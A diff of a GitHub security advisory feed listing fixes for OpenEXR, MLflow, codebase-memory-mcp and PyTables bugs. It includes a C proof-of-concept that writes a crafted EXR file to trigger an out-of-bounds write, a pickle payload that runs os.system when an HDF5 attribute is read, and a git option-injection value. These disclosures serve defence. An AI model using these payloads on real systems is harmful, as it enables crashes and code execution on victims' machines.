-</ul>
-<pre><code class="language-c">memcpy (row0, &amp;s[0], n);
-memcpy (row1, &amp;s[4], n);
-memcpy (row2, &amp;s[8], n);
-memcpy (row3, &amp;s[12], n);
-</code></pre>
-<p>These four writes copy decoded B44 pixel blocks into row0–row3, which now point to memory before the scratch buffer. 
-The same pattern is present in the encoder path (ht_apply_impl), lines 431–432, where row0–row3 are read rather than written, producing an out-of-bounds read.</p>
-<h3 id="poc">PoC</h3>
-<p>The PoC generates a valid B44 scanline EXR file (268435456 × 9, single HALF channel) and immediately decodes it. During decompression, uncompress_b44_impl() computes <code>row0 += y * nx</code>, with y=8 and nx=268435456, the product exceeds INT_MAX, triggering a signed integer overflow that displaces row0 before the scratch buffer. The subsequent memcpy() writes to this invalid address, causing the crash. The generated file /tmp/poc_b44.exr can be replayed independently on any OpenEXR installation.</p>
-<pre><code class="language-poc.cpp">#include &lt;openexr.h&gt;
-#include &lt;inttypes.h&gt;
-#include &lt;stdint.h&gt;
-#include &lt;stdio.h&gt;
-#include &lt;stdlib.h&gt;
-#include &lt;string.h&gt;
-
-#define CHECK(call)                                                  
-    do {                                                             
-        exr_result_t _rv = (call);                                   
-        if (_rv != EXR_ERR_SUCCESS) {                                
-            fprintf(stderr, "%s failed (%d)\n", #call, (int)_rv);   
-            goto fail;                                               
-        }                                                            
-    } while (0)
-
-static void fill_blocks(uint8_t* out, uint64_t n) {
-    for (uint64_t i = 0; i &lt; n; i++, out += 3) {
-        out[0] = 0x00; out[1] = 0x00; out[2] = (13u &lt;&lt; 2);
-    }
-}
-
-int main(void) {
-    const int64_t  W      = 268435456;
-    const int64_t  H      = 9;
-    const char*    path   = "/tmp/poc_b44.exr";
-
-    const uint64_t blocks = (uint64_t)(W / 4) * 2 + 1;
-    const uint64_t psz    = blocks * 3;
-
-    uint8_t* packed = (uint8_t*) malloc(psz);
-    exr_context_t         ctxt   = NULL;
-    exr_context_initializer_t cinit = EXR_DEFAULT_CONTEXT_INITIALIZER;
-    int                   part   = -1;
-    exr_chunk_info_t      cinfo;
-    exr_decode_pipeline_t dec    = EXR_DECODE_PIPELINE_INITIALIZER;
-    uint16_t              dummy  = 0;
-    int                   ok     = 0;
-
-    if (!packed) { fprintf(stderr, "malloc failed\n"); return 1; }
-    fill_blocks(packed, blocks);
-
-    CHECK(exr_start_write(&amp;ctxt, path, EXR_WRITE_FILE_DIRECTLY, &amp;cinit));
-    CHECK(exr_add_part(ctxt, "scan", EXR_STORAGE_SCANLINE, &amp;part));
-    CHECK(exr_initialize_required_attr_simple(
-              ctxt, part, (int32_t)W, (int32_t)H, EXR_COMPRESSION_B44));
-    CHECK(exr_add_channel(ctxt, part, "Y", EXR_PIXEL_HALF,
-                          EXR_PERCEPTUALLY_LOGARITHMIC, 1, 1));
-    CHECK(exr_write_header(ctxt));
-    CHECK(exr_write_scanline_chunk(ctxt, part, 0, packed, psz));
-    exr_finish(&amp;ctxt); ctxt = NULL;
-
-    fprintf(stderr, "[*] wrote %s  W=%"PRId64" H=%"PRId64 "  packed=%"PRIu64" bytes\n", path, W, H, psz);
-
-
-    CHECK(exr_start_read(&amp;ctxt, path, &amp;cinit));
-    CHECK(exr_read_scanline_chunk_info(ctxt, 0, 0, &amp;cinfo));
-    CHECK(exr_decoding_initialize(ctxt, 0, &amp;cinfo, &amp;dec));
-
-    dec.channels[0].decode_to_ptr          = (uint8_t*)&amp;dummy;
-    dec.channels[0].user_pixel_stride      = 2;
-    dec.channels[0].user_line_stride       = dec.channels[0].width * 2;
-    dec.channels[0].user_bytes_per_element = 2;
-    dec.channels[0].user_data_type         = dec.channels[0].data_type;
-
-    CHECK(exr_decoding_choose_default_routines(ctxt, 0, &amp;dec));
-    dec.unpack_and_convert_fn = NULL; 
-
-    fprintf(stderr, "[*] calling exr_decoding_run()h\n");
-    fflush(stderr);
-
-
-    CHECK(exr_decoding_run(ctxt, 0, &amp;dec));
-    ok = 1;
-
-fail:
-    if (ctxt) { exr_decoding_destroy(ctxt, &amp;dec); exr_finish(&amp;ctxt); }
-    free(packed);
-    return ok ? 0 : 1;
-}
-</code></pre>
-<h3 id="asan-trace">ASAN Trace</h3>
-<pre><code>openexr/src/lib/OpenEXRCore/internal_b44.c:561:23: runtime error:
-    signed integer overflow: 8 * 268435456 cannot be represented in type 'int'
-    #0 in uncompress_b44_impl  internal_b44.c:561
-    #1 in internal_exr_undo_b44  internal_b44.c:706
-    #2 in decompress_data  compression.c:444
-    #3 in exr_uncompress_chunk  compression.c:541
-    #4 in exr_decoding_run  decoding.c:580
-    #5 in main  poc.c:83
-
-=================================================================
-==PID==ERROR: AddressSanitizer: SEGV on unknown address 0x7fe65cfbc800
-==PID==The signal is caused by a WRITE memory access.
-    #0 in memcpy  (libc)
-    #1 in uncompress_b44_impl  internal_b44.c:599
-    #2 in internal_exr_undo_b44  internal_b44.c:706
-    #3 in decompress_data  compression.c:444
-    #4 in exr_uncompress_chunk  compression.c:541
-    #5 in exr_decoding_run  decoding.c:580
-    #6 in main  poc.c:83
-
-SUMMARY: AddressSanitizer: SEGV — WRITE via memcpy in uncompress_b44_impl internal_b44.c:599
-</code></pre>
-<h3 id="impact">Impact</h3>
-<p>A crafted B44 or B44A EXR file can cause an out-of-bounds write in any application that decodes it via exr_decoding_run(). 
-Consequences range from immediate crash (most likely) to corruption of adjacent heap allocations (layout-dependent).</p>
-<h3 id="references">References</h3>
-<ul>
-<li><a href="https://github.com/AcademySoftwareFoundation/openexr/security/advisories/GHSA-h762-rhv3-h25v">https://github.com/AcademySoftwareFoundation/openexr/security/advisories/GHSA-h762-rhv3-h25v</a></li>
-<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-34544">https://nvd.nist.gov/vuln/detail/CVE-2026-34544</a></li>
-<li><a href="https://github.com/AcademySoftwareFoundation/openexr/commit/35e7aa35e22c1975606be86e859f31cc1fc598ee">https://github.com/AcademySoftwareFoundation/openexr/commit/35e7aa35e22c1975606be86e859f31cc1fc598ee</a></li>
-<li><a href="https://github.com/AcademySoftwareFoundation/openexr/releases/tag/v3.4.8">https://github.com/AcademySoftwareFoundation/openexr/releases/tag/v3.4.8</a></li>
-<li><a href="https://github.com/AcademySoftwareFoundation/openexr/releases/tag/v3.2.7">https://github.com/AcademySoftwareFoundation/openexr/releases/tag/v3.2.7</a></li>
-<li><a href="https://github.com/AcademySoftwareFoundation/openexr/releases/tag/v3.3.9">https://github.com/AcademySoftwareFoundation/openexr/releases/tag/v3.3.9</a></li>
-<li><a href="https://github.com/pypa/advisory-database/tree/main/vulns/openexr/PYSEC-2026-2847.yaml">https://github.com/pypa/advisory-database/tree/main/vulns/openexr/PYSEC-2026-2847.yaml</a></li>
-<li><a href="https://github.com/advisories/GHSA-h762-rhv3-h25v">https://github.com/advisories/GHSA-h762-rhv3-h25v</a></li>
-</ul>
-]]></content>
-        <author>
-            <name>GitHub</name>
-            <email>GitHub@noreply.github.com</email>
-            <uri>https://github.com/advisories/GHSA-h762-rhv3-h25v</uri>
-        </author>
-        <category label="severity" term="HIGH"/>
-        <published>2026-04-03T21:47:07.000Z</published>
-    </entry>
-    <entry>
-        <title type="html"><![CDATA[[mlflow] MLflow FileStore trace IDs allow path traversal and arbitrary file writes]]></title>
-        <id>https://github.com/advisories/GHSA-wqmh-qccw-pqwf</id>
-        <link href="https://github.com/advisories/GHSA-wqmh-qccw-pqwf"/>
-        <updated>2026-12-01T14:28:58.000Z</updated>
-        <content type="html"><![CDATA[<p>MLflow 3.17.1 and earlier contains a path traversal vulnerability in the FileStore tracking backend that allows unauthenticated attackers to control filesystem paths by submitting a crafted trace ID containing traversal sequences to the POST /api/3.0/mlflow/traces endpoint. Attackers can exploit FileStore.start_trace() to write trace_info.yaml, request_metadata, and tag files with attacker-controlled metadata outside the intended experiment trace directory, subject to the server process's filesystem permissions. FileStore is the default tracking backend before MLflow 3.7.0 and opt-in thereafter (the default changed to a SQLite database), so deployments in the earlier part of the affected range are vulnerable without special configuration while later ones are affected only when FileStore is explicitly selected.</p>
-<h3 id="references">References</h3>
-<ul>
-<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-53995">https://nvd.nist.gov/vuln/detail/CVE-2026-53995</a></li>
-<li><a href="https://github.com/mlflow/mlflow/pull/26842">https://github.com/mlflow/mlflow/pull/26842</a></li>
-<li><a href="https://github.com/SaiTeja-Erukude/CVE-2026-53995-mlflow-path-traversal">https://github.com/SaiTeja-Erukude/CVE-2026-53995-mlflow-path-traversal</a></li>
-<li><a href="https://www.vulncheck.com/advisories/mlflow-path-traversal-via-trace-id-api">https://www.vulncheck.com/advisories/mlflow-path-traversal-via-trace-id-api</a></li>
-<li><a href="https://github.com/mlflow/mlflow/issues/26979">https://github.com/mlflow/mlflow/issues/26979</a></li>
-<li><a href="https://github.com/mlflow/mlflow/commit/31ff9e56f5038d61ec75344518912945f60dffec">https://github.com/mlflow/mlflow/commit/31ff9e56f5038d61ec75344518912945f60dffec</a></li>
-<li><a href="https://github.com/mlflow/mlflow/commit/d64cc8b673f71d29d93a7845fc179946ad56a881">https://github.com/mlflow/mlflow/commit/d64cc8b673f71d29d93a7845fc179946ad56a881</a></li>
-<li><a href="https://github.com/mlflow/mlflow/releases/tag/v3.18.0">https://github.com/mlflow/mlflow/releases/tag/v3.18.0</a></li>
-<li><a href="https://github.com/advisories/GHSA-wqmh-qccw-pqwf">https://github.com/advisories/GHSA-wqmh-qccw-pqwf</a></li>
-</ul>
-]]></content>
-        <author>
-            <name>GitHub</name>
-            <email>GitHub@noreply.github.com</email>
-            <uri>https://github.com/advisories/GHSA-wqmh-qccw-pqwf</uri>
-        </author>
-        <category label="severity" term="HIGH"/>
-        <published>2026-10-20T00:31:59.000Z</published>
-    </entry>
-    <entry>
-        <title type="html"><![CDATA[[codebase-memory-mcp] codebase-memory-mcp: Catastrophic backtracking in .gitignore glob matching lets a repository stall the indexer]]></title>
-        <id>https://github.com/advisories/GHSA-cjhf-76h2-4hwg</id>
-        <link href="https://github.com/advisories/GHSA-cjhf-76h2-4hwg"/>
-        <updated>2026-12-01T00:49:37.000Z</updated>
-        <content type="html"><![CDATA[<h3 id="summary">Summary</h3>
-<p>The indexer's own <code>.gitignore</code> matcher implemented <code>*</code> and <code>**</code> by backtracking without a bound. A pattern crafted with many wildcards, matched against a long path, made the matcher's work grow exponentially, so a repository could stall discovery indefinitely with a single ignore rule.</p>
-<h3 id="impact">Impact</h3>
-<p>Indexing a malicious repository hung the indexing job and, before the daemon isolated workers, the server. Availability only.</p>
-<h3 id="patches">Patches</h3>
-<p>Fixed in stable 0.10.0 by bounding matching work. In the verified v0.12.1 release, matching uses a shared 20,000-step budget. On exhaustion, the legacy matcher returns a non-match; the checked matcher reports an explicit limit/exhaustion result rather than a partial matching decision. The deterministic exhaustion regression passed. This bounds the matching work; it does not claim that every expensive input is eliminated.</p>
-<h3 id="workarounds">Workarounds</h3>
-<p>Upgrade to a fixed release. codebase-memory-mcp recommends v0.12.1, which has been verified to contain this fix.</p>
-<h3 id="credit">Credit</h3>
-<p>Reported privately by Aaron (@aaronjmars). codebase-memory-mcp thanks them for the report and careful follow-up.</p>
-<h3 id="references">References</h3>
-<ul>
-<li><a href="https://github.com/DeusData/codebase-memory-mcp/security/advisories/GHSA-cjhf-76h2-4hwg">https://github.com/DeusData/codebase-memory-mcp/security/advisories/GHSA-cjhf-76h2-4hwg</a></li>
-<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-114499">https://nvd.nist.gov/vuln/detail/CVE-2026-114499</a></li>
-<li><a href="https://github.com/DeusData/codebase-memory-mcp/pull/1464">https://github.com/DeusData/codebase-memory-mcp/pull/1464</a></li>
-<li><a href="https://github.com/DeusData/codebase-memory-mcp/commit/886a8856a4e4a2ad3ba602d07e45c3b450117f6b">https://github.com/DeusData/codebase-memory-mcp/commit/886a8856a4e4a2ad3ba602d07e45c3b450117f6b</a></li>
-<li><a href="https://github.com/DeusData/codebase-memory-mcp/releases/tag/v0.10.0">https://github.com/DeusData/codebase-memory-mcp/releases/tag/v0.10.0</a></li>
-<li><a href="https://github.com/advisories/GHSA-cjhf-76h2-4hwg">https://github.com/advisories/GHSA-cjhf-76h2-4hwg</a></li>
-</ul>
-]]></content>
-        <author>
-            <name>GitHub</name>
-            <email>GitHub@noreply.github.com</email>
-            <uri>https://github.com/advisories/GHSA-cjhf-76h2-4hwg</uri>
-        </author>
-        <category label="severity" term="MODERATE"/>
-        <published>2026-12-01T00:49:36.000Z</published>
-    </entry>
-    <entry>
-        <title type="html"><![CDATA[[codebase-memory-mcp] codebase-memory-mcp: UI process-kill route skipped the ownership check on Windows, allowing termination of arbitrary processes]]></title>
-        <id>https://github.com/advisories/GHSA-r2qv-x3rg-p49m</id>
-        <link href="https://github.com/advisories/GHSA-r2qv-x3rg-p49m"/>
-        <updated>2026-12-01T00:47:37.000Z</updated>
-        <content type="html"><![CDATA[<h3 id="summary">Summary</h3>
-<p>The optional graph UI exposed a <code>POST /api/process-kill</code> route to stop indexing jobs it had spawned. On POSIX the handler verified that the target PID belonged to one of its own jobs; on Windows that check was compiled out, so any PID could be passed to <code>TerminateProcess</code>.</p>
-<h3 id="impact">Impact</h3>
-<p>On Windows with the optional UI enabled, a requester able to reach this endpoint could terminate a process that the server's user was permitted to terminate. This advisory covers the missing ownership check on the target PID.</p>
-<h3 id="patches">Patches</h3>
-<p>The vulnerable route was removed. The first fixed native and npm release is 0.9.1-rc.1; the first verified fixed stable PyPI release is 0.10.0. The Host-header changes in 0.9.0 did not repair the missing Windows PID ownership check. codebase-memory-mcp has verified that published v0.12.1 has no arbitrary-PID process-kill route and that the removed endpoint returns 404. The recommended upgrade for every distribution is v0.12.1; codebase-memory-mcp does not rely on historical PyPI prerelease delivery.</p>
-<h3 id="workarounds">Workarounds</h3>
-<p>On affected Windows versions, do not enable the optional UI. Upgrade to a fixed stable release; the verified recommendation is v0.12.1. codebase-memory-mcp does not recommend relying on historical prerelease package delivery.</p>
-<h3 id="credit">Credit</h3>
-<p>Reported privately by Aaron (@aaronjmars), who identified the remaining Windows gap after the initial remediation. codebase-memory-mcp thanks them.</p>
-<h3 id="references">References</h3>
-<ul>
-<li><a href="https://github.com/DeusData/codebase-memory-mcp/security/advisories/GHSA-r2qv-x3rg-p49m">https://github.com/DeusData/codebase-memory-mcp/security/advisories/GHSA-r2qv-x3rg-p49m</a></li>
-<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-114497">https://nvd.nist.gov/vuln/detail/CVE-2026-114497</a></li>
-<li><a href="https://github.com/DeusData/codebase-memory-mcp/pull/1139">https://github.com/DeusData/codebase-memory-mcp/pull/1139</a></li>
-<li><a href="https://github.com/DeusData/codebase-memory-mcp/commit/0baddf788737b1b0792f5af7ac63e05de87f382a">https://github.com/DeusData/codebase-memory-mcp/commit/0baddf788737b1b0792f5af7ac63e05de87f382a</a></li>
-<li><a href="https://github.com/DeusData/codebase-memory-mcp/releases/tag/v0.10.0">https://github.com/DeusData/codebase-memory-mcp/releases/tag/v0.10.0</a></li>
-<li><a href="https://github.com/DeusData/codebase-memory-mcp/releases/tag/v0.9.1-rc.1">https://github.com/DeusData/codebase-memory-mcp/releases/tag/v0.9.1-rc.1</a></li>
-<li><a href="https://github.com/advisories/GHSA-r2qv-x3rg-p49m">https://github.com/advisories/GHSA-r2qv-x3rg-p49m</a></li>
-</ul>
-]]></content>
-        <author>
-            <name>GitHub</name>
-            <email>GitHub@noreply.github.com</email>
-            <uri>https://github.com/advisories/GHSA-r2qv-x3rg-p49m</uri>
-        </author>
-        <category label="severity" term="MODERATE"/>
-        <published>2026-12-01T00:47:36.000Z</published>
-    </entry>
-    <entry>
-        <title type="html"><![CDATA[[codebase-memory-mcp] codebase-memory-mcp: git option injection through base_branch in detect_changes allows writing a file outside the project]]></title>
-        <id>https://github.com/advisories/GHSA-2vj2-hwgx-6f23</id>
-        <link href="https://github.com/advisories/GHSA-2vj2-hwgx-6f23"/>
-        <updated>2026-12-01T00:41:55.000Z</updated>
-        <content type="html"><![CDATA[<h3 id="summary">Summary</h3>
-<p>Before 0.9.0 the <code>base_branch</code> argument of the <code>detect_changes</code> tool was checked for shell metacharacters but not for a leading dash. The value was placed in the revision position of a <code>git diff</code> invocation, so a value shaped like a git option was honoured by git. An option such as <code>--output=&lt;path&gt;</code> made git write its diff to a caller-chosen file.</p>
-<h3 id="impact">Impact</h3>
-<p>A caller of detect_changes can create or overwrite a file with Git diff output at a caller-chosen path, subject to the server process's permissions. This is the demonstrated integrity impact; arbitrary code execution was not demonstrated.</p>
-<h3 id="patches">Patches</h3>
-<p>Fixed in stable 0.9.0. Option-like values are rejected before Git is invoked. In the verified v0.12.1 release, both since and its base_branch alias pass through the leading-dash check, and the regression verifies rejection.</p>
-<h3 id="workarounds">Workarounds</h3>
-<p>Upgrade to a fixed release. codebase-memory-mcp recommends v0.12.1, which was verified to contain this fix.</p>
-<h3 id="credit">Credit</h3>
-<p>Reported privately by Aaron (@aaronjmars). codebase-memory-mcp thanks them for the report and re-verification.</p>
-<h3 id="references">References</h3>
-<ul>
-<li><a href="https://github.com/DeusData/codebase-memory-mcp/security/advisories/GHSA-2vj2-hwgx-6f23">https://github.com/DeusData/codebase-memory-mcp/security/advisories/GHSA-2vj2-hwgx-6f23</a></li>
-<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-114496">https://nvd.nist.gov/vuln/detail/CVE-2026-114496</a></li>
-<li><a href="https://github.com/DeusData/codebase-memory-mcp/pull/941">https://github.com/DeusData/codebase-memory-mcp/pull/941</a></li>
-<li><a href="https://github.com/DeusData/codebase-memory-mcp/commit/72e6a14adb50a37a245eb6ec79c9eb31eee48951">https://github.com/DeusData/codebase-memory-mcp/commit/72e6a14adb50a37a245eb6ec79c9eb31eee48951</a></li>
-<li><a href="https://github.com/DeusData/codebase-memory-mcp/releases/tag/v0.9.0">https://github.com/DeusData/codebase-memory-mcp/releases/tag/v0.9.0</a></li>
-<li><a href="https://github.com/advisories/GHSA-2vj2-hwgx-6f23">https://github.com/advisories/GHSA-2vj2-hwgx-6f23</a></li>
-</ul>
-]]></content>
-        <author>
-            <name>GitHub</name>
-            <email>GitHub@noreply.github.com</email>
-            <uri>https://github.com/advisories/GHSA-2vj2-hwgx-6f23</uri>
-        </author>
-        <category label="severity" term="MODERATE"/>
-        <published>2026-12-01T00:41:55.000Z</published>
-    </entry>
-    <entry>
-        <title type="html"><![CDATA[[codebase-memory-mcp] codebase-memory-mcp: Heap buffer overflow on artifact import via int-truncated decompression capacity]]></title>
-        <id>https://github.com/advisories/GHSA-8xwq-xv2x-853r</id>
-        <link href="https://github.com/advisories/GHSA-8xwq-xv2x-853r"/>
-        <updated>2026-12-01T00:40:00.000Z</updated>
-        <content type="html"><![CDATA[<h3 id="summary">Summary</h3>
-<p>When a repository contains a <code>.codebase-memory/</code> artifact, indexing it imports the artifact automatically. Before 0.9.0 the decompression buffer was allocated with the 64-bit <code>original_size</code> from the attacker-controlled <code>artifact.json</code>, but the capacity handed to the Zstandard decompressor was truncated to <code>int</code>. A size with bit 31 set became negative, was sign-extended back to a huge <code>size_t</code>, and the decompressor wrote the frame's full content past the real allocation.</p>
-<h3 id="impact">Impact</h3>
-<p>Indexing a malicious repository could corrupt heap memory with attacker-controlled bytes: a reliable crash and potentially code execution. No extra interaction beyond indexing the repository is needed.</p>
-<h3 id="patches">Patches</h3>
-<p>Fixed in stable 0.9.0. The import path takes the decompressed size from the Zstandard frame header, validates it against the metadata and a size cap, and uses the same size_t capacity for allocation and decompression. The decoded length is checked. codebase-memory-mcp has verified this correction in published v0.12.1, together with the size-mismatch regression. That regression is not a direct multi-gigabyte reproduction; this advisory does not claim that all decompression resource-exhaustion cases are eliminated.</p>
-<h3 id="workarounds">Workarounds</h3>
-<p>Upgrade to a fixed release; the codebase-memory-mcp verified recommendation is v0.12.1. On affected versions, avoid indexing untrusted repositories that contain a .codebase-memory/ artifact.</p>
-<h3 id="credit">Credit</h3>
-<p>Reported privately by Aaron (@aaronjmars). codebase-memory-mcp thanks them for the precise report and re-verification.</p>
-<h3 id="references">References</h3>
-<ul>
-<li><a href="https://github.com/DeusData/codebase-memory-mcp/security/advisories/GHSA-8xwq-xv2x-853r">https://github.com/DeusData/codebase-memory-mcp/security/advisories/GHSA-8xwq-xv2x-853r</a></li>
-<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-114495">https://nvd.nist.gov/vuln/detail/CVE-2026-114495</a></li>
-<li><a href="https://github.com/DeusData/codebase-memory-mcp/pull/941">https://github.com/DeusData/codebase-memory-mcp/pull/941</a></li>
-<li><a href="https://github.com/DeusData/codebase-memory-mcp/commit/a2f09c7ce97205147f127c2c8b12861bf74a02a3">https://github.com/DeusData/codebase-memory-mcp/commit/a2f09c7ce97205147f127c2c8b12861bf74a02a3</a></li>
-<li><a href="https://github.com/DeusData/codebase-memory-mcp/releases/tag/v0.9.0">https://github.com/DeusData/codebase-memory-mcp/releases/tag/v0.9.0</a></li>
-<li><a href="https://github.com/advisories/GHSA-8xwq-xv2x-853r">https://github.com/advisories/GHSA-8xwq-xv2x-853r</a></li>
-</ul>
-]]></content>
-        <author>
-            <name>GitHub</name>
-            <email>GitHub@noreply.github.com</email>
-            <uri>https://github.com/advisories/GHSA-8xwq-xv2x-853r</uri>
-        </author>
-        <category label="severity" term="HIGH"/>
-        <published>2026-12-01T00:39:56.000Z</published>
-    </entry>
-    <entry>
-        <title type="html"><![CDATA[[codebase-memory-mcp] codebase-memory-mcp: Stack out-of-bounds write in query_graph via a RETURN or WITH clause with more than 32 items]]></title>
-        <id>https://github.com/advisories/GHSA-vpgh-g3jg-ggx9</id>
-        <link href="https://github.com/advisories/GHSA-vpgh-g3jg-ggx9"/>
-        <updated>2026-12-01T00:37:14.000Z</updated>
-        <content type="html"><![CDATA[<h3 id="summary">Summary</h3>
-<p>Before 0.9.0 the Cypher parser did not bound the number of projection items in a <code>RETURN</code> or <code>WITH</code> clause, while the projection executors indexed fixed 32-element stack arrays with a loop bounded by the parsed count. A query with more than 32 projection items written through the <code>query_graph</code> tool wrote past those arrays. A related path read uninitialized stack slots when building result columns, even when no node matched.</p>
-<h3 id="impact">Impact</h3>
-<p>Stack memory corruption in the server process from a single tool argument: a reliable crash, and potentially worse depending on layout. Reachable by any caller of <code>query_graph</code>, including an agent whose queries are influenced by untrusted content.</p>
-<h3 id="patches">Patches</h3>
-<p>Fixed in stable 0.9.0. Projection counts are checked before execution. In the verified v0.12.1 release, RETURN is bounded to 32 items and WITH to 16 items; oversized clauses are rejected rather than silently truncated. Both projection-limit regressions passed in the release-source verification.</p>
-<h3 id="workarounds">Workarounds</h3>
-<p>Upgrade to a fixed release. codebase-memory-mcp recommends v0.12.1, which has been verified to contain this fix.</p>
-<h3 id="credit">Credit</h3>
-<p>Reported privately by Aaron (@aaronjmars). codebase-memory-mcpthanks them for the thorough report and re-verification.</p>
-<h3 id="references">References</h3>
-<ul>
-<li><a href="https://github.com/DeusData/codebase-memory-mcp/security/advisories/GHSA-vpgh-g3jg-ggx9">https://github.com/DeusData/codebase-memory-mcp/security/advisories/GHSA-vpgh-g3jg-ggx9</a></li>
-<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-114494">https://nvd.nist.gov/vuln/detail/CVE-2026-114494</a></li>
-<li><a href="https://github.com/DeusData/codebase-memory-mcp/pull/941">https://github.com/DeusData/codebase-memory-mcp/pull/941</a></li>
-<li><a href="https://github.com/DeusData/codebase-memory-mcp/commit/e69e0844dbc1c737ebd3d17e97007d0f5cf16beb">https://github.com/DeusData/codebase-memory-mcp/commit/e69e0844dbc1c737ebd3d17e97007d0f5cf16beb</a></li>
-<li><a href="https://github.com/DeusData/codebase-memory-mcp/releases/tag/v0.9.0">https://github.com/DeusData/codebase-memory-mcp/releases/tag/v0.9.0</a></li>
-<li><a href="https://github.com/advisories/GHSA-vpgh-g3jg-ggx9">https://github.com/advisories/GHSA-vpgh-g3jg-ggx9</a></li>
-</ul>
-]]></content>
-        <author>
-            <name>GitHub</name>
-            <email>GitHub@noreply.github.com</email>
-            <uri>https://github.com/advisories/GHSA-vpgh-g3jg-ggx9</uri>
-        </author>
-        <category label="severity" term="HIGH"/>
-        <published>2026-12-01T00:37:12.000Z</published>
-    </entry>
-    <entry>
-        <title type="html"><![CDATA[[tables] PyTables: Remote code execution via auto-unpickled HDF5 attributes]]></title>
-        <id>https://github.com/advisories/GHSA-3r7g-mq96-7hhc</id>
-        <link href="https://github.com/advisories/GHSA-3r7g-mq96-7hhc"/>
-        <updated>2026-11-30T21:48:01.000Z</updated>
-        <content type="html"><![CDATA[<h3 id="summary">Summary</h3>
-<p>PyTables stores non-primitive Python objects as pickled HDF5 attributes and, on read, auto-unpickles them using a heuristic (a <code>numpy.bytes_</code> scalar whose value ends in <code>b'.'</code> is treated as a pickle) with no allowlist and no safe unpickler. As a result, merely opening a malicious <code>.h5</code> file and reading a metadata attribute can execute attacker-controlled code. HDF5 is widely perceived as a safe, code-free data format (like <code>.npy</code> / Parquet), so consumers do not expect that reading metadata runs code.</p>
-<h3 id="affected">Affected</h3>
-<p><code>tables</code> (PyTables) <code>&lt;= 3.12</code>. <code>pandas.read_hdf()</code> builds on PyTables and reads node attributes, widening reach. v3.12 keeps automatic unpickling enabled by default for compatibility; see the workaround below.</p>
-<h3 id="root-cause-tablesattributesetpy">Root cause (<code>tables/attributeset.py</code>)</h3>
-<ul>
-<li><code>maybe_pickled</code> heuristic (~lines 326-330): any <code>np.bytes_</code> attribute ending in <code>b'.'</code> is assumed
-to be a pickle.</li>
-<li><code>pickle.loads(value)</code> at <del>lines 345 / 358 / 361 / 374 / 377, reached from
-<code>AttributeSet.__getattr__</code> (</del>308) and <code>AttributeSet.__getitem__</code> (~592).</li>
-</ul>
-<p>Until v3.12 there was no opt-out. v3.12 adds <code>allow_pickle=False</code> / <code>ALLOW_PICKLE = False</code>, but automatic unpickling remains enabled by default.</p>
-<h3 id="proof-of-concept-verified-on-tables3111-python-312">Proof of Concept (verified on <code>tables==3.11.1</code>, Python 3.12)</h3>
-<p><code>attacker.py</code> (crafts the file; executes nothing):</p>
-<pre><code class="language-python">import sys, os, tables
-
-class Exploit:
-    def __reduce__(self):
-        return (os.system, ("touch " + sys.argv[1],))
-
-f = tables.open_file("malicious.h5", mode="w")
-f.root._v_attrs.description = Exploit()  # pickled into an HDF5 attribute
-f.close()
-</code></pre>
-<p><code>victim.py</code> (stock PyTables; opens the untrusted file and reads one attribute):</p>
-<pre><code class="language-python">import tables
-
-f = tables.open_file("malicious.h5", mode="r")
-desc = f.root._v_attrs.description  # triggers pickle.loads()
-f.close()
-</code></pre>
-<p>Run:</p>
-<pre><code class="language-bash">python3 attacker.py "$PWD/SENTINEL"   # no SENTINEL yet
-python3 victim.py                     # SENTINEL created =&gt; code execution
-</code></pre>
-<p>Observed: after crafting, no sentinel; after the victim reads one attribute, the sentinel file is created. <code>pip-audit</code> on 3.11.1 reported no known vulnerabilities. The stored pickle references <code>posix.system</code> (<code>os.system</code>), so the payload is portable and needs none of the attacker's classes on the victim side.</p>
-<p>Attachments:</p>
-<ul>
-<li><a href="https://github.com/user-attachments/files/30632202/pytables_attacker.py">pytables_attacker.py</a></li>
-<li><a href="https://github.com/user-attachments/files/30632204/pytables_victim.py">pytables_victim.py</a></li>
-</ul>
-<h3 id="impact">Impact</h3>
-<p>Opening or reading an untrusted <code>.h5</code> file (a routine operation, for example in data pipelines, ML services, notebooks, or via <code>pandas.read_hdf</code>) results in arbitrary code execution.</p>
-<h3 id="workaround--mitigation-v312">Workaround / Mitigation (v3.12)</h3>
-<p>v3.12 still unpickles automatically by default. For untrusted files, disable it per file:</p>
-<pre><code class="language-python">import tables
-
-with tables.open_file("untrusted.h5", allow_pickle=False) as h5file:
-    ...
-</code></pre>
-<p>or globally for newly opened files:</p>
-<pre><code class="language-python">import tables
-
-tables.parameters.ALLOW_PICKLE = False
-</code></pre>
-<p>The same per-file option can be passed through pandas as <code>pandas.read_hdf(..., allow_pickle=False)</code> or <code>pandas.HDFStore(..., allow_pickle=False)</code>.</p>
-<p><code>ptdump</code> keeps unpickling disabled unless <code>--allow-pickle</code> is given.</p>
-<h3 id="prior-art--precedent">Prior art / precedent</h3>
-<p>This mirrors numpy CVE-2019-6446 (silent pickle-on-<code>np.load</code> was accepted as a vulnerability; numpy switched <code>allow_pickle</code> to default <code>False</code>). The trigger here is very broad (any byte attribute ending in <code>'.'</code>), and attributes are ubiquitous metadata.</p>
-<h3 id="suggested-fix">Suggested fix</h3>
-<p>v3.12 adds an explicit per-file and global opt-out (<code>allow_pickle=False</code> / <code>ALLOW_PICKLE = False</code>) and a warning when serializing pickle data. Automatic unpickling remains enabled by default for compatibility, and is expected to be disabled by default in v3.13.</p>
-<h3 id="references">References</h3>
-<ul>
-<li><a href="https://github.com/PyTables/PyTables/security/advisories/GHSA-3r7g-mq96-7hhc">https://github.com/PyTables/PyTables/security/advisories/GHSA-3r7g-mq96-7hhc</a></li>
-<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-134019">https://nvd.nist.gov/vuln/detail/CVE-2026-134019</a></li>
-<li><a href="https://github.com/PyTables/PyTables/commit/8ae7154191676c2ab12ba36450972d0be77efde3">https://github.com/PyTables/PyTables/commit/8ae7154191676c2ab12ba36450972d0be77efde3</a></li>
-<li><a href="https://github.com/PyTables/PyTables/blob/967fb5120dffd7768bf7f3fec14b04f169335ec5/RELEASE_NOTES.rst#L156-L178">https://github.com/PyTables/PyTables/blob/967fb5120dffd7768bf7f3fec14b04f169335ec5/RELEASE_NOTES.rst#L156-L178</a></li>
